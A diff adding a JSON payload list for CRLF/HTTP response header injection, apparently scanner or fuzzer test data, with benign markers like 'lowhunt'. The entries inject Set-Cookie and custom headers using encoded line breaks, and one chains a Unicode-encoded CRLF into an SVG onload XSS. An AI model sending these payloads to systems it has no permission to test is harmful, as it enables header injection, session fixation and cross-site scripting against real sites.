@@ -1,0 +1,63 @@
+[
+ {
+  "payload": "foo%0d%0a%0d%0a<script>lowhunt</script>",
+  "expect": "header",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "%0d%0aSet-Cookie: lowhunt=1",
+  "expect": "header",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "%E5%98%8A%E5%98%8DX-Injected: lowhunt",
+  "expect": "header",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "\r\nX-Injected: lowhunt",
+  "expect": "header",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "%0aX-Injected: lowhunt",
+  "expect": "header",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "%0d%0aX-Injected: lowhunt",
+  "expect": "header",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "%E5%98%8A%E5%98%8Dcontent-type:text/html%E5%98%8A%E5%98%8Dlocation:%E5%98%8A%E5%98%8D%E5%98%8A%E5%98%8D%E5%98%BCsvg/onload=alert%28document.domain%28%29%E5%98%BE",
+  "expect": "header",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ }
+]
